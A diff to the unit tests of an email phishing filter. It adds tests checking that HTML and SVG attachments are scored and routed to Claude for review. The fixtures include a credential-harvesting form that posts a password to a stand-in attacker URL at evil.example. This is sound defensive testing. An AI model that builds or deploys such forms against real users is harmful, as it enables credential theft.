@@ -2,6 +2,7 @@ import configparser
 import importlib.util
 import logging
 import pathlib
+import subprocess
 import unittest
 from unittest.mock import patch
 from email.message import EmailMessage
@@ -474,6 +475,33 @@ class FishcatcherHardeningTests(unittest.TestCase):
         safe_msg.add_attachment(b"%PDF-1.4", maintype="application", subtype="pdf", filename="befund.pdf")
         self.assertEqual(fc.check_attachments(safe_msg), 0)
         self.assertFalse(fc.requires_claude_review(safe_msg))
+
+    def test_html_attachment_is_scored_and_forces_claude_review(self):
+        form = b'<form action="https://evil.example/login"><input type="password"></form>'
+        for maintype, subtype, filename in (
+            ("text", "html", "Rechnung.html"),
+            ("application", "octet-stream", "Rechnung.HTM"),
+            ("image", "svg+xml", "scan.svg"),
+        ):
+            with self.subTest(filename=filename):
+                msg = make_msg("Kunde <k@firma.de>", "Rechnung", "Siehe Anhang.")
+                msg.add_attachment(form, maintype=maintype, subtype=subtype, filename=filename)
+                self.assertIn("https://evil.example/login", fc.get_body(msg))
+                self.assertTrue(fc.requires_claude_review(msg))
+                _, details = fc.calculate_score(msg)
+                self.assertTrue(any(d.startswith("html_forms=") for d in details), details)
+
+    def test_html_attachment_reaches_claude_despite_long_text(self):
+        msg = make_msg("Kunde <k@firma.de>", "Rechnung", "Harmloser Text. " * 400)
+        msg.add_attachment(b'<a href="https://evil.example/login">Anmelden</a>',
+                           maintype="text", subtype="html", filename="Rechnung.html")
+        config = configparser.ConfigParser()
+        done = subprocess.CompletedProcess([], 0, stdout="PHISHING \u2014 Test", stderr="")
+        with patch.object(fc.subprocess, "run", return_value=done) as run:
+            self.assertIs(fc.ask_claude(msg, config, []), True)
+        prompt = run.call_args[0][0][2]
+        self.assertIn("Rechnung.html", prompt)
+        self.assertIn("https://evil.example/login", prompt)
 
     def test_from_domain_spoofing_allows_legit_subdomains_and_new_brands(self):
         for sender in (
